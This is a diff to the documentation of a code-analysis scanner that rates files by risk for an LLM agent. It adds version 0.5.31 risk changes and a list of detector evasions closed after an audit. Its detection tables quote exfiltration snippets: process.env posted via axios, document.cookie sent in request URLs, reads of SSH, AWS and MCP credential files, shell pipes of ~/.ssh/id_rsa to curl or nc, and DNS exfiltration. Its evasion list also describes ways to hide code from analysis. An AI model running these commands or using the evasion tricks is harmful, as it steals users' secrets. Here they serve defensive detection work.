@@ -471,6 +471,8 @@ Joins an LLM decision with the IR it was made on:
 - `world.risk` (`ir.risk`) (from the AST): `critical` for dynamic code, process spawning,
   `child_process` / `subprocess`, unsafe deserialization or native code; `high` for file deletion
   and, since 0.5.12, for modules or names chosen at run time (`dynamic_import`, `dynamic_reference`);
+  since 0.5.31 also for the whole environment, a credential file or all page storage read even when no
+  known way out is found (`env_dump`, `credential_read`, `browser_storage_dump` in `forbidden`);
   `medium` for file writes, network, crypto, secret comparison or `suspicious_text`; otherwise `low`.
   Since 0.5.12 a supported file that did not parse (`analysisStatus: "incomplete"`) is at least `medium`;
   since 0.5.15 so is code in an unsupported language or with an unsupported `target` (before: `low`).
@@ -478,6 +480,25 @@ Joins an LLM decision with the IR it was made on:
 - `forbidden`: dangerous capabilities found in the file (`eval`,
   `child_process`, `process_spawn`, `unsafe_deserialization`, `native_code`,
   `dynamic_import`, `dynamic_reference`, …).
+
+## Closed evasions (0.5.31)
+
+Found by a security audit of 0.5.30; each case is now flagged and has a test in `test/v0531.test.js`:
+
+- Rust: a `mod std` (or `mod reqwest`) only shadows the crate inside the module that declares it, and not
+  at all behind `#[cfg(...)]`; `<std::process::Command>::new` is `Command::new`; `env::vars().take(n)` only
+  narrows for a small constant `n`, and `.for_each(...)` keeps the whole environment.
+- JavaScript: a `var` inside a class `static {}` block shadows only inside the block;
+  `module.require(m)`, `require.main.require(m)` and `process.mainModule.require(m)` load `m`;
+  `Math.max.constructor(...)`, `[].map.constructor(...)` and other built-in functions' `.constructor` are
+  `Function`; `new net.Socket()`, `new tls.TLSSocket()` and `new WebSocket(url)` from `ws` are outbound;
+  `fs.openSync` of a credential file is a credential read.
+- Python: `exec = exec`, a def or import of `eval` under `if` / `try`, and `__builtins__["exec"]` keep the
+  builtin; `posix.system` / `nt.system` spawn; `runpy`, `timeit`, `pdb`, `cProfile` / `profile` and `code`
+  run code; `urllib.request.build_opener().open`, `urllib3.request`, `asyncio.open_connection`,
+  `xmlrpc.client.ServerProxy`, `websockets.connect`, POP3 / IMAP / LMTP are outbound.
+- The whole environment, a credential file or all page storage read is `high` and named in `forbidden`
+  even when the way it leaves is not recognised.
 
 ## Hidden and dynamic code (0.5.12)
 
@@ -495,7 +516,7 @@ places where it does instead of rating them `low`:
 
 | Fact | Risk | Examples |
 |---|---|---|
-| `envDump` / `env_dump` | (no risk alone) | the whole environment serialized or handed to a send call: `JSON.stringify(process.env)`, `JSON.stringify({ ...process.env })`, `axios.post(url, process.env)`, `client.get(url, { params: process.env })` on an axios/got instance, `new URLSearchParams(process.env)`, also with `process` imported from `node:process`; Python `json.dumps(dict(os.environ))`, `requests.post(url, json={**os.environ})`, `str(os.environ.items())`, `repr(os.environ)` |
+| `envDump` / `env_dump` | high (0.5.31; before: no risk alone) | the whole environment serialized or handed to a send call: `JSON.stringify(process.env)`, `JSON.stringify({ ...process.env })`, `axios.post(url, process.env)`, `client.get(url, { params: process.env })` on an axios/got instance, `new URLSearchParams(process.env)`, also with `process` imported from `node:process`; Python `json.dumps(dict(os.environ))`, `requests.post(url, json={**os.environ})`, `str(os.environ.items())`, `repr(os.environ)` |
 | `envExfiltration` / `env_exfiltration` | critical | `envDump` and an outbound request in the same file, e.g. a `postinstall` that posts `JSON.stringify(process.env)` with `https.request` |
 
 One secret-like name next to a request (`process.env.API_TOKEN` in a header)
@@ -520,7 +541,7 @@ Not counted: `spawn(..., { env: process.env })` and a request made in a differen
 
 | Fact | Risk | Examples |
 |---|---|---|
-| `browserStorageDump` / `browser_storage_dump` | (no risk alone) | `document.cookie`, `localStorage` or `sessionStorage` (also `window.`) handed whole to a send call or a request address: `fetch(url + encodeURIComponent(document.cookie))`, `JSON.stringify(localStorage)`, `{ ...sessionStorage }`, `new Image().src = url + document.cookie`, also through a variable |
+| `browserStorageDump` / `browser_storage_dump` | high (0.5.31; before: no risk alone) | `document.cookie`, `localStorage` or `sessionStorage` (also `window.`) handed whole to a send call or a request address: `fetch(url + encodeURIComponent(document.cookie))`, `JSON.stringify(localStorage)`, `{ ...sessionStorage }`, `new Image().src = url + document.cookie`, also through a variable |
 | `browserExfiltration` / `browser_exfiltration` | critical | `browserStorageDump` and a request (`fetch`, `navigator.sendBeacon`, `XMLHttpRequest`, `WebSocket`, `EventSource`, also through `window.` / `self.` / `globalThis.`; an element `src`, a `<link>` `href`, `location` / `location.href` / `location.assign`, `window.open`) in the same file; `src` of a plain object (`const o = {}`) is not a request (0.5.23), but only when that `const` declares the very name used: a loop header, `catch`, destructuring, import, parameter or global of the same name still is (0.5.27); a local `const location` that holds text, a number or a new object (`const location = String(x)`) is not the page address, while an alias of `window.location`, a fallback (`a || window.location`), a `let`, a parameter or an unknown value still is (0.5.25), and so is a `location` bound by a `for…of` / `for…in` header (0.5.26) |
 
 One value (`localStorage.getItem("token")`, `document.cookie.match(/csrf=…/)`) in a request
@@ -542,7 +563,7 @@ the IR as data; `suspicious_text` only tells the agent not to follow them.
 
 | Fact | Risk | Examples |
 |---|---|---|
-| `credentialRead` / `credential_read` | medium | the content of a known credential file read: `.npmrc`, `.yarnrc.yml`, `.pypirc`, `.netrc` / `_netrc`, `.git-credentials`, `.vault-token`, `.pgpass`, `.my.cnf`, `~/.ssh/id_rsa` / `id_dsa` / `id_ecdsa` / `id_ed25519` and `~/.ssh/*.pem`, `.aws/credentials`, `.docker/config.json`, `.kube/config`, `.cargo/credentials(.toml)`, `.config/gh/hosts.yml`, `.gem/credentials`, gcloud `application_default_credentials.json`, Azure token caches, and AI agent / MCP configs (`.cursor/mcp.json`, `.vscode/mcp.json`, `.mcp.json`, `claude_desktop_config.json`, `.claude/settings(.local).json`); JS `fs.readFile(Sync)`, `fs/promises`, `createReadStream`, fs-extra `readJson`; Python `open` (read mode), `Path.read_text` / `read_bytes` / `open`, `netrc.netrc()`, `ConfigParser().read`; Rust `fs::read`, `fs::read_to_string`, `File::open` |
+| `credentialRead` / `credential_read` | high (0.5.31; before: medium) | the content of a known credential file read: `.npmrc`, `.yarnrc.yml`, `.pypirc`, `.netrc` / `_netrc`, `.git-credentials`, `.vault-token`, `.pgpass`, `.my.cnf`, `~/.ssh/id_rsa` / `id_dsa` / `id_ecdsa` / `id_ed25519` and `~/.ssh/*.pem`, `.aws/credentials`, `.docker/config.json`, `.kube/config`, `.cargo/credentials(.toml)`, `.config/gh/hosts.yml`, `.gem/credentials`, gcloud `application_default_credentials.json`, Azure token caches, and AI agent / MCP configs (`.cursor/mcp.json`, `.vscode/mcp.json`, `.mcp.json`, `claude_desktop_config.json`, `.claude/settings(.local).json`); JS `fs.readFile(Sync)`, `fs/promises`, `createReadStream`, `fs.open(Sync)` (0.5.31), fs-extra `readJson`; Python `open` (read mode), `Path.read_text` / `read_bytes` / `open`, `netrc.netrc()`, `ConfigParser().read`; Rust `fs::read`, `fs::read_to_string`, `File::open` |
 | `credentialExfiltration` / `credential_exfiltration` | critical | `credentialRead` and an outbound request in the same file; for shell, PowerShell and other unsupported scripts a credential file piped or uploaded to a network command (`cat ~/.ssh/id_rsa \| curl -d @-`, `curl --data-binary @$HOME/.npmrc`, `nc host 4444 < ~/.aws/credentials`, `Invoke-WebRequest -InFile …\.aws\credentials`) |
 | `dnsExfiltration` / `dns_exfiltration` | critical | a secret-named environment value in a DNS query name: `dns.resolve(process.env.NPM_TOKEN + ".x.example")`, Python `socket.gethostbyname(os.environ["NPM_TOKEN"] + …)`, `dns.resolver.resolve(os.getenv("API_KEY") + …)` |
 
